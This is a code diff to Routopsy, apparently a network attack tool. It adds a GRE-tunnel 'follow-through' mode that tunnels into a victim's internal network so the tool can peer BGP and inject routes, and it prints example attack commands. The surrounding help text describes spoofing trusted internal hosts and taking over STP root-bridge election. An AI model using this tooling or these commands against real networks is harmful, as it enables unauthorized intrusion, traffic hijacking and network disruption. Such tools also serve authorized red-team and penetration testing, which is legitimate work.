@@ -265,6 +265,60 @@ def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
               'target network to confirm delivery.')
 
 
+def run_gre_connect(interface, target, local_ip, routes, key, disconnect):
+    """Self-contained kernel-GRE plumbing for Phase 3 routing follow-through.
+
+    Creates (or with ``disconnect`` removes) a kernel GRE tunnel to the victim
+    endpoint and steers the internal target(s) through it, so Routopsy's normal
+    --scan/--attack engine can peer a routing protocol (BGP) over the decap with
+    no engine changes.
+    """
+    from routopsy.protocols import gre
+
+    ifname = gre.gre_interface_name()
+
+    if disconnect:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Removing kernel GRE tunnel {}'.format(ifname))
+        if gre.tear_down_gre(ifname):
+            print(Fore.GREEN + Style.BRIGHT + '[+]Removed {}'.format(ifname))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]Could not remove {} (already gone, or not root?).'.format(ifname))
+        return
+
+    route_list = []
+    if routes:
+        route_list = [r.strip() for r in str(routes).split(',') if r.strip()]
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Bringing up kernel GRE {} -> {} via {}{}'.format(
+              ifname, target, interface,
+              ' (key {})'.format(key) if key is not None else ''))
+    try:
+        gre.bring_up_gre(target, interface, inner_cidr=local_ip, key=key,
+                         routes=route_list, name=ifname)
+    except Exception as exc:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]Failed to bring up {}: {}\n'
+              '    Needs root (run under sudo) and the ip_gre kernel module.'.format(
+                  ifname, exc))
+        sys.exit(1)
+
+    print(Fore.GREEN + Style.BRIGHT + '[+]{} is up{}{}'.format(
+        ifname,
+        ' with {}'.format(local_ip) if local_ip else '',
+        ' routing {}'.format(', '.join(route_list)) if route_list else ''))
+    print(Fore.CYAN + Style.BRIGHT +
+          '[+]Traffic to the routed target(s) now goes GRE->{} (decapsulated '
+          'inward). Replies return to your underlay address un-encapsulated, so '
+          'peer BGP (TCP tolerates the asymmetry), e.g.:\n'
+          '      sudo -E uv run routopsy --scan --attack --protocol bgp '
+          '--interface {} --target <internal-bgp-peer> --inject <prefix>\n'
+          '    When done, tear it down:\n'
+          '      sudo -E uv run routopsy --gre-connect {} --gre-disconnect'.format(
+              target, interface, target))
+
+
 def run_lldp_scan(interface, timeout):
     """Self-contained passive LLDP recon: listen on an interface, report neighbours.
 
@@ -1063,6 +1117,10 @@ def cli():
     parser.add_argument('--gre-spoof-src', required=False, metavar='IP', help='Forge this inner source address for --gre-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to the --interface IP (round-trips).')
     parser.add_argument('--gre-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --gre-inject (default 3).')
     parser.add_argument('--gre-listen', required=False, type=float, default=0.0, metavar='SECONDS', help='For --gre-inject: capture replies to the inner source for this many seconds (confirms a live foothold when the source is your own/reachable address).')
+    parser.add_argument('--gre-connect', required=False, metavar='ENDPOINT_IP', help='GRE routing follow-through (Phase 3): create a kernel GRE tunnel to the endpoint and steer --gre-route target(s) through it, giving routopsy\'s --scan/--attack engine a real interface into the far network (reachable via the decap). Replies return un-encapsulated, so peer BGP (TCP tolerates it). Needs --interface (underlay dev) and root. Remove with --gre-disconnect.')
+    parser.add_argument('--gre-local-ip', required=False, metavar='CIDR', help='Inner/overlay address to assign to the kernel GRE tunnel for --gre-connect, e.g. 10.0.0.66/30 (optional).')
+    parser.add_argument('--gre-route', required=False, metavar='CIDR[,CIDR...]', help='Internal destination(s) to route through the --gre-connect tunnel (e.g. an internal BGP peer /32). Comma-separated.')
+    parser.add_argument('--gre-disconnect', required=False, action='store_true', help='Tear down the kernel GRE tunnel created by --gre-connect.')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
     parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
@@ -1135,6 +1193,24 @@ def cli():
         run_gre_inject(args.interface, args.gre_inject, args.gre_inner_target,
                        args.gre_inner_src, args.gre_spoof_src, gre_key,
                        args.gre_count, args.gre_listen)
+        sys.exit(0)
+
+    # --gre-connect is the Phase 3 kernel-GRE plumbing: create/remove a kernel
+    # GRE netdev so the normal engine can peer BGP over the decap. Handle+exit.
+    if args.gre_connect:
+        if not args.gre_disconnect:
+            if not args.interface or not utility.check_if_interface_exists(args.interface):
+                print('Please provide a valid --interface (underlay device) for --gre-connect.')
+                sys.exit(1)
+        gre_ckey = None
+        if args.gre_key:
+            try:
+                gre_ckey = int(str(args.gre_key).split(',')[0], 0)
+            except ValueError:
+                print('--gre-key must be an integer (32-bit).')
+                sys.exit(1)
+        run_gre_connect(args.interface, args.gre_connect, args.gre_local_ip,
+                        args.gre_route, gre_ckey, args.gre_disconnect)
         sys.exit(0)
 
     # --vxlan-inject is the Phase 2 companion: a self-contained overlay
